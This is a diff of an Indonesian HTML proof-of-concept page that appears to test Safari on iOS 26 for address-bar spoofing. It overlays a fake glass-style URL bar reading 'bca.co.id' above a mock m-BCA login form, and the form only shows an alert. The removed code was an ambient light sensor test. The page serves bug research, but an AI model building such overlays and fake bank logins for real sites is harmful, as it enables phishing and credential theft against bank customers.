@@ -2,121 +2,201 @@
 <html lang="id">
 <head>
 <meta charset="utf-8">
-<meta name="viewport" content="width=device-width, initial-scale=1">
-<title>Ambient Light Sensor Test - PoC</title>
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<title>Liquid Glass Spoof Test - PoC</title>
+<meta name="apple-mobile-web-app-capable" content="yes">
 <style>
-body{font-family:-apple-system,sans-serif;background:#111;color:#fff;padding:20px;text-align:center}
-button{display:block;width:100%;padding:16px;margin:12px 0;font-size:17px;border-radius:12px;border:0;background:#0A84FF;color:#fff;font-weight:700}
-button:nth-child(2){background:#30D158}
-button:nth-child(3){background:#FF9F0A}
-.card{background:#1c1c1e;padding:16px;border-radius:12px;margin:12px 0;text-align:left;font-size:14px;line-height:1.6;word-break:break-all}
-.big{font-size:42px;font-weight:800;margin:10px 0}
-.red{color:#FF453A;font-weight:700}
-.green{color:#30D158;font-weight:700}
+* { margin:0; padding:0; box-sizing:border-box; }
+body {
+  font-family: -apple-system, BlinkMacSystemFont, sans-serif;
+  background: linear-gradient(180deg, #0A84FF 0%, #64D2FF 40%, #E5E5EA 100%);
+  min-height: 200vh;
+  padding-top: 0;
+  overflow-x: hidden;
+}
+
+/* FAKE LIQUID GLASS ADDRESS BAR - Ini yang nempel di atas, nutupin address bar asli */
+.fake-bar {
+  position: fixed;
+  top: 0;
+  left: 0;
+  right: 0;
+  z-index: 9999;
+  /* Liquid Glass effect iOS 26: transparan + blur + border */
+  background: rgba(255,255,255,0.35);
+  backdrop-filter: blur(25px) saturate(180%);
+  -webkit-backdrop-filter: blur(25px) saturate(180%);
+  border-bottom: 1px solid rgba(255,255,255,0.5);
+  box-shadow: 0 8px 32px rgba(0,0,0,0.15);
+  padding: 12px 12px 10px;
+  padding-top: calc(12px + env(safe-area-inset-top));
+  display: flex;
+  align-items: center;
+  gap: 8px;
+}
+
+.fake-bar .lock {
+  font-size: 12px;
+}
+.fake-bar .url-pill {
+  flex: 1;
+  background: rgba(255,255,255,0.6);
+  backdrop-filter: blur(20px);
+  -webkit-backdrop-filter: blur(20px);
+  border-radius: 20px;
+  padding: 8px 12px;
+  font-size: 14px;
+  font-weight: 600;
+  color: #000;
+  text-align: center;
+  border: 1px solid rgba(255,255,255,0.7);
+  box-shadow: inset 0 1px 0 rgba(255,255,255,0.8);
+  white-space: nowrap;
+  overflow: hidden;
+  text-overflow: ellipsis;
+}
+.fake-bar .reload {
+  font-size: 16px;
+  opacity: 0.7;
+}
+
+/* Konten asli PoC di bawah fake bar */
+.content {
+  padding: 120px 20px 20px;
+  text-align: center;
+  color: #fff;
+}
+.content h1 { font-size: 28px; margin-bottom: 12px; text-shadow: 0 2px 10px rgba(0,0,0,0.3); }
+.content p { font-size: 15px; line-height: 1.6; opacity: 0.9; }
+.card {
+  background: rgba(255,255,255,0.85);
+  backdrop-filter: blur(20px);
+  -webkit-backdrop-filter: blur(20px);
+  color: #000;
+  border-radius: 16px;
+  padding: 20px;
+  margin: 20px 0;
+  text-align: left;
+  box-shadow: 0 8px 32px rgba(0,0,0,0.15);
+}
+.card h3 { margin-bottom: 8px; }
+.card input {
+  width: 100%;
+  padding: 12px;
+  margin: 8px 0;
+  border: 1px solid #ccc;
+  border-radius: 10px;
+  font-size: 16px;
+}
+.card button {
+  width: 100%;
+  padding: 14px;
+  background: #0A84FF;
+  color: #fff;
+  border: 0;
+  border-radius: 12px;
+  font-size: 17px;
+  font-weight: 700;
+  margin-top: 10px;
+}
+.log {
+  background: #000;
+  color: #30D158;
+  font-family: monospace;
+  font-size: 12px;
+  padding: 12px;
+  border-radius: 12px;
+  text-align: left;
+  margin-top: 16px;
+  word-break: break-all;
+}
+.toggle-bar {
+  position: fixed;
+  bottom: 20px;
+  left: 50%;
+  transform: translateX(-50%);
+  z-index: 10000;
+  background: #000;
+  color: #fff;
+  padding: 12px 20px;
+  border-radius: 30px;
+  font-size: 14px;
+  font-weight: 700;
+  border: 1px solid #fff;
+}
 </style>
 </head>
 <body>
-<h2>Ambient Light Sensor Test</h2>
-<p>PoC by Sarwo Edi Wibowo<br>TEST ONLY - iOS 18.7 / Safari</p>
 
-<div class="card">
-<b>Cara Tes:</b><br>
-1. Tap tombol 1. Lihat apakah Safari support sensor ini.<br>
-2. Kalau support, tap tombol 2 buat mulai baca.<br>
-3. Tutupin kamera depan / sensor atas HP lu pake jari (biar gelap) 5 detik, terus buka lagi (biar terang).<br>
-4. Lihat angka Lux-nya: kalau berubah pas lu tutup / buka = <span class="red">LEAK / BUG</span><br>
-5. Kalau angka-nya tetep 0 / error / Not Supported = <span class="green">AMAN</span>
+<!-- FAKE ADDRESS BAR - Ini yang mau nutupin address bar asli iOS 26 -->
+<div class="fake-bar" id="fakeBar">
+  <span class="lock">🔒</span>
+  <div class="url-pill" id="urlPill">bca.co.id</div>
+  <span class="reload">↻</span>
 </div>
 
-<div class="card">
-Nilai Cahaya Saat Ini:<br>
-<div class="big" id="lux">--- lux</div>
-Status: <span id="status">Belum dites</span><br>
-Terakhir update: <span id="last">-</span>
+<div class="content">
+  <h2>Liquid Glass Spoof Test</h2>
+  <p>PoC by Sarwo Edi Wibowo<br>TEST ONLY - BUKAN BCA ASLI<br><br>
+  URL asli halaman ini: <b>0x403for.github.io/liquid-glass.html</b><br>
+  URL yang ditampilin fake bar di atas: <b>bca.co.id</b><br><br>
+  Kalau fake bar di atas keliatan nempel + nyatu sama address bar asli iOS 26 (Liquid Glass), dan korban gak bisa bedain mana yang asli mana yang palsu = <b>BUG</b><br>
+  Kalau fake bar-nya keliatan jelas beda / ada 2 address bar bertumpuk = <b>AMAN</b>
+  </p>
+
+  <div class="card">
+    <h3>m-BCA - TEST PoC</h3>
+    <p style="font-size:13px;color:#666;">Ini form palsu buat tes, jangan isi password asli.</p>
+    <input placeholder="User ID (dummy)">
+    <input placeholder="Password (dummy)" type="password">
+    <button onclick="alert('Ini PoC, bukan login beneran')">Login</button>
+  </div>
+
+  <div class="card">
+    <h3>Cara Tes:</h3>
+    <p style="font-size:14px;line-height:1.6;">
+    1. Buka halaman ini di <b>Safari iOS 26</b><br>
+    2. Scroll ke atas sampe mentok (biar address bar asli muncul)<br>
+    3. Lihat address bar: ada 1 atau 2?<br>
+    4. Tap tombol di bawah buat ganti-ganti URL palsu<br>
+    5. Screenshot address bar-nya
+    </p>
+    <button onclick="gantiUrl('bca.co.id')" style="background:#30D158;">Ganti jadi bca.co.id</button>
+    <button onclick="gantiUrl('apple.com')" style="background:#000;">Ganti jadi apple.com</button>
+    <button onclick="gantiUrl('google.com')" style="background:#FF9F0A;">Ganti jadi google.com</button>
+    <button onclick="toggleBar()" style="background:#FF453A;">Sembunyikan / Munculin Fake Bar</button>
+  </div>
+
+  <div class="log" id="log">Log:<br>Loaded - iOS 26 Liquid Glass Test</div>
+
+  <p style="margin-top:30px;font-size:13px;opacity:0.8;">Scroll ke bawah terus, fake bar-nya harusnya tetep nempel di atas (fixed).<br><br><br><br><br><br>Scroll test...<br><br><br><br><br><br>Scroll test...<br><br><br><br><br><br>Bawah halaman</p>
 </div>
 
-<button onclick="cekSupport()">1. CEK APAKAH SAFARI SUPPORT?</button>
-<button onclick="mulaiSensor()">2. MULAI BACA SENSOR</button>
-<button onclick="cekLegacy()">3. CEK CARA LAMA (DeviceLightEvent)</button>
-
-<div class="card" id="log">Log:<br>Belum ada aksi...</div>
+<div class="toggle-bar" onclick="toggleBar()">Tap buat Hide / Show Fake Bar</div>
 
 <script>
-let sensor = null;
 function log(t){
   document.getElementById('log').innerHTML += '<br>['+new Date().toLocaleTimeString()+'] '+t;
-  console.log(t);
 }
-
-function cekSupport(){
-  log('--- CEK SUPPORT ---');
-  log('UserAgent: '+navigator.userAgent.slice(0,100));
-  log('AmbientLightSensor di window? ' + ('AmbientLightSensor' in window));
-  log('DeviceLightEvent di window? ' + ('ondevicelight' in window));
-  log('Sensor API di window? ' + ('Sensor' in window));
-
-  if('AmbientLightSensor' in window){
-    log('SUPPORT! Lanjut ke tombol 2');
-    document.getElementById('status').textContent = 'SUPPORT - Lanjut tes';
-    document.getElementById('status').style.color = '#FF453A';
+function gantiUrl(u){
+  document.getElementById('urlPill').textContent = u;
+  log('Fake URL diganti jadi: '+u);
+}
+function toggleBar(){
+  let b = document.getElementById('fakeBar');
+  if(b.style.display==='none'){
+    b.style.display='flex';
+    log('Fake Bar DIMUNCULIN lagi');
   } else {
-    log('TIDAK SUPPORT - Safari iOS blokir AmbientLightSensor');
-    log('Ini AMAN, bukan bug. Stop, jangan dilaporin.');
-    document.getElementById('status').textContent = 'TIDAK SUPPORT - AMAN';
-    document.getElementById('status').style.color = '#30D158';
-    document.getElementById('lux').textContent = 'N/A';
+    b.style.display='none';
+    log('Fake Bar DISEMBUNYIKAN - sekarang keliatan address bar asli');
   }
 }
-
-function mulaiSensor(){
-  if(!('AmbientLightSensor' in window)){
-    log('Gak bisa mulai, Safari tidak support. Tap tombol 1 dulu.');
-    return;
-  }
-  try{
-    sensor = new AmbientLightSensor();
-    sensor.onreading = ()=>{
-      let v = sensor.illuminance;
-      document.getElementById('lux').textContent = v + ' lux';
-      document.getElementById('last').textContent = new Date().toLocaleTimeString();
-      document.getElementById('status').textContent = 'MEMBACA... Tutupin sensor HP lu sekarang!';
-      log('Reading: '+v+' lux');
-      // Ubah warna background sesuai cahaya, biar keliatan visual
-      if(v < 10) document.body.style.background = '#000';
-      else if(v < 100) document.body.style.background = '#222';
-      else if(v < 1000) document.body.style.background = '#555';
-      else document.body.style.background = '#999';
-    };
-    sensor.onerror = (e)=>{
-      log('ERROR sensor: '+e.error.name+' - '+e.error.message);
-      document.getElementById('status').textContent = 'ERROR: '+e.error.name;
-    };
-    sensor.start();
-    log('Sensor dimulai... Tutupin kamera depan HP lu 5 detik!');
-  }catch(e){
-    log('GAGAL start sensor: '+e.name+' - '+e.message);
-    document.getElementById('status').textContent = 'GAGAL: '+e.name;
-  }
-}
-
-function cekLegacy(){
-  log('--- CEK LEGACY DeviceLightEvent ---');
-  if('ondevicelight' in window){
-    log('DeviceLightEvent ADA, pasang listener...');
-    window.addEventListener('devicelight', (e)=>{
-      log('DeviceLightEvent: value='+e.value+' lux');
-      document.getElementById('lux').textContent = e.value + ' lux (legacy)';
-    });
-    log('Listener dipasang, tutupin sensor HP lu...');
-  } else {
-    log('DeviceLightEvent TIDAK ADA di Safari ini - AMAN');
-  }
-}
-
-// Auto cek pas load
 window.onload = ()=>{
-  log('Halaman loaded');
-  log('AmbientLightSensor support? '+('AmbientLightSensor' in window));
+  log('UserAgent: '+navigator.userAgent.slice(0,120));
+  log('URL asli: '+location.href);
+  log('Fake URL: bca.co.id');
+  log('Cek: apakah ada 1 atau 2 address bar di atas?');
 };
 </script>
 </body>
